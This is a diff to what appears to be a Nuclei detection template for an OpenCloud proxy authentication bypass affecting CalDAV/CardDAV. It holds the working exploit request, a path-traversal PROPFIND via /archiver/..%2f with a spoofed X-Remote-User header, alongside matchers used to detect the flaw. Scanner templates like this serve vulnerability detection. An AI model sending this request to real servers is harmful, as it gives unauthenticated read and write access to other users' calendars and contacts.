@@ -5,17 +5,7 @@ info:
   author: k11h-de
   severity: critical
   description: |
-    The OpenCloud proxy classifies a request as a public-share archive request using the
-    raw URL path (the /archiver prefix plus any public-token), while the router selects the
-    backend route using the normalized path. A request to
-    /archiver/..%2fcaldav/<user>/?public-token=<any> therefore skips the proxy's 401
-    authentication challenge but is routed to the CalDAV/CardDAV backend. On deployments with
-    a proxy route that sets remote_user_header (for example the documented Radicale
-    integration), the client-supplied X-Remote-User header is forwarded unchanged, so an
-    unauthenticated attacker can read, create, modify and delete any user's calendars and
-    contacts by naming the victim in that header. The default configuration has no such route.
-    Note: Radicale creates the collections of the probe user on first access, so a successful
-    match leaves empty collections for "nuclei-probe" on the target.
+    The OpenCloud proxy classifies a request as a public-share archive request using the raw URL path (the /archiver prefix plus any public-token), while the router selects the backend route using the normalized path. A request to /archiver/..%2fcaldav/<user>/?public-token=<any> therefore skips the proxy's 401 authentication challenge but is routed to the CalDAV/CardDAV backend. On deployments with a proxy route that sets remote_user_header (for example the documented Radicale integration), the client-supplied X-Remote-User header is forwarded unchanged, so an unauthenticated attacker can read, create, modify and delete any user's calendars and contacts by naming the victim in that header.
   impact: |
     Unauthenticated attackers gain full read and write access to the calendars and address books of any user. File data is not affected.
   remediation: |
@@ -26,9 +16,7 @@ info:
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
     cvss-score: 9.1
-    cwe-id:
-      - CWE-290
-      - CWE-647
+    cwe-id: CWE-290,CWE-647
   metadata:
     verified: true
     max-request: 2
@@ -39,36 +27,35 @@ info:
   tags: opencloud,auth-bypass,caldav,carddav,unauth,vuln
 
 variables:
-  probe_user: "nuclei-probe"
+  probe_user: "{{rand_text_alpha(8)}}"
+  token: "{{rand_text_alpha(6)}}"
+
+flow: http(1) && http(2)
 
 http:
   - raw:
-      # 1. Control: the direct CalDAV route is protected by the proxy (401 challenge).
-      - |-
+      - |
         PROPFIND /caldav/{{probe_user}}/ HTTP/1.1
         Host: {{Hostname}}
         X-Remote-User: {{probe_user}}
         Depth: 0
-        Connection: close
 
-      # 2. Raw path starts with /archiver and carries a public-token, so the proxy treats it
-      #    as a public-share request; the normalized path is routed to the CalDAV backend
-      #    with the client-supplied X-Remote-User header.
-      - |-
-        PROPFIND /archiver/..%2fcaldav/{{probe_user}}/?public-token=nuclei HTTP/1.1
+    matchers:
+      - type: dsl
+        dsl:
+          - "status_code == 401"
+        internal: true
+
+  - raw:
+      - |
+        PROPFIND /archiver/..%2fcaldav/{{probe_user}}/?public-token={{token}} HTTP/1.1
         Host: {{Hostname}}
         X-Remote-User: {{probe_user}}
         Depth: 0
-        Connection: close
 
-    matchers-condition: and
     matchers:
-      # Vulnerable only if the direct route is proxy-protected (integration deployed) and the
-      # bypass path reaches the backend as the probe user (207 Multi-Status). Patched proxies
-      # reject the bypass path; instances without the integration fail the first condition.
       - type: dsl
         dsl:
-          - 'status_code_1 == 401'
-          - 'status_code_2 == 207'
-          - 'contains(body_2, "multistatus")'
+          - "status_code == 207"
+          - 'contains(body, "multistatus")'
         condition: and
